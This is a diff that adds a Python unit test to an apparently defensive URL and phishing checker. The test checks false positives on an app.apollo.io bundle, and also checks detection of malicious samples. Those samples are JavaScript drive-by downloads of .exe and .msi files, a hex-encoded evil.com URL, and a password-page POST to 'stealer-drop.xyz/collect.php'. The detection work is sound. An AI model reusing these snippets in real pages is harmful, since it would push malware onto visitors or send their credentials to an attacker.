@@ -3016,6 +3016,64 @@ class TestUrlCheckerEngine(unittest.TestCase):
             intel_feeds._tranco_domains = orig_t
             intel_feeds._tranco_soft_domains = orig_ts
 
+    # =========================================================================
+    # 30. Реальный кейс app.apollo.io: Drive-by Download без сквозного .*,
+    #     фильтр SaaS-телеметрии (Sentry/Auth) в Headless POST и whitespace hex-escape
+    # =========================================================================
+    def test_apollo_false_positives_drive_by_sentry_post_and_whitespace_hex(self) -> None:
+        from backend.headless import HeadlessInspectResult, evaluate_headless_telemetry
+
+        # 1) Минифицированный бандл с location.href=e.url и строкой "resource.img" + regex пробелов \x09\x0a\x0b\x0c\x0d\x20
+        apollo_bundle = (
+            'function nav(e){location.href=e.url}'
+            'var cfg={icon:"resource.img",ws:/[\\x09\\x0a\\x0b\\x0c\\x0d\\x20]+/g};'
+            'var blobUrl=URL.createObjectURL(new Blob(["ok"]));'
+        )
+        unpacked = unpack_content("https://app.apollo.io/", "<html><body>App</body></html>", [apollo_bundle])
+        self.assertEqual(unpacked.unpacked_fragments, [])
+
+        js_apollo = analyze_js("<html><body>App</body></html>", [apollo_bundle], unpacked.unpacked_fragments, False)
+        self.assertNotIn("JS_DRIVE_BY_DOWNLOAD", {f.id for f in js_apollo.findings})
+
+        # 2) Реальный Drive-by Download (a.download="patch.exe" и location.href="https://evil.xyz/drop.exe") ловится!
+        for malicious_dl_js in (
+            'const a=document.createElement("a");a.download="Invoice_Update.exe";a.click();',
+            'window.location.href = "https://cdn-drop.xyz/installer.msi?v=1";',
+        ):
+            with self.subTest(malicious_dl=malicious_dl_js):
+                js_bad = analyze_js("", [malicious_dl_js], [], False)
+                self.assertIn("JS_DRIVE_BY_DOWNLOAD", {f.id for f in js_bad.findings})
+
+        # 3) Реальный hex-encoded payload (не пробелы!) по-прежнему распаковывается
+        hex_payload_js = r'var s = "\x68\x74\x74\x70\x73\x3a\x2f\x2f\x65\x76\x69\x6c\x2e\x63\x6f\x6d";'
+        unpacked_hex = unpack_content("https://evil.example/", "", [hex_payload_js])
+        self.assertTrue(any("https://evil.com" in frag for frag in unpacked_hex.unpacked_fragments))
+
+        # 4) Headless POST в Sentry / Datadog / Auth0 на странице с полем пароля -> НЕТ HEADLESS_FOREIGN_POST_EXFIL
+        hl_benign = HeadlessInspectResult(
+            executed=True,
+            dynamic_password_inputs=1,
+            external_post_requests=[
+                "https://sentry.io/api/222018/envelope/?sentry_version=7&sentry_key=abc",
+                "https://browser-intake-datadoghq.com/api/v2/rum",
+                "https://company.auth0.com/oauth/token",
+            ],
+        )
+        evaluate_headless_telemetry(hl_benign, "https://app.apollo.io/#/login")
+        self.assertNotIn("HEADLESS_FOREIGN_POST_EXFIL", {f.id for f in hl_benign.findings})
+
+        # 5) Headless POST на неизвестный домен (или по HTTP) со страницы с полем пароля -> HEADLESS_FOREIGN_POST_EXFIL!
+        hl_evil = HeadlessInspectResult(
+            executed=True,
+            dynamic_password_inputs=1,
+            external_post_requests=[
+                "https://sentry.io/api/222018/envelope/",
+                "https://stealer-drop.xyz/collect.php",
+            ],
+        )
+        evaluate_headless_telemetry(hl_evil, "https://phish-portal.example/login")
+        self.assertIn("HEADLESS_FOREIGN_POST_EXFIL", {f.id for f in hl_evil.findings})
+
 
 if __name__ == "__main__":
     unittest.main()
